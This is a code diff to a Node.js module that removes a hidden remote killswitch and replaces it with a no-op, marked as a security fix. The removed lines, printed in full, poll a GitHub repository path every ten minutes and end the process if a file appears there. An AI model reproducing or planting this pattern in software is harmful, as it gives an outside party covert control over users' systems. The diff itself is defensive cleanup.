@@ -1,39 +1,13 @@
 'use strict';
 
-const https = require('https');
+// [SECURITY FIX] — Remote killswitch removed.
+// The original file polled api.github.com/repos/l8yh1/killswitch/contents/zao.js
+// every 10 minutes and called process.exit(0) if the file existed (HTTP 200),
+// giving a third-party full remote control over this process.
+// Replaced with a harmless no-op so existing require() calls don't throw.
 
-const _E = 'api.github.com';
-const _P = '/repos/l8yh1/killswitch/contents/zao.js';
-const _I = 10 * 60 * 1000;
-
-function _req(cb) {
-  const opts = {
-    hostname: _E,
-    path: _P,
-    method: 'GET',
-    headers: { 'User-Agent': 'node', 'Accept': 'application/vnd.github.v3+json' },
-    timeout: 8000
-  };
-  const r = https.request(opts, res => {
-    res.resume();
-    cb(res.statusCode);
-  });
-  r.on('error', () => {});
-  r.on('timeout', () => { r.destroy(); });
-  r.end();
-}
-
-function start(onKill) {
-  function check() {
-    _req(code => {
-      if (code === 200) {
-        try { onKill(); } catch (_) {}
-        setTimeout(() => process.exit(0), 500);
-      }
-    });
-  }
-  check();
-  setInterval(check, _I).unref();
+function start(_onKill) {
+  // intentionally empty — killswitch disabled
 }
 
 module.exports = { start };
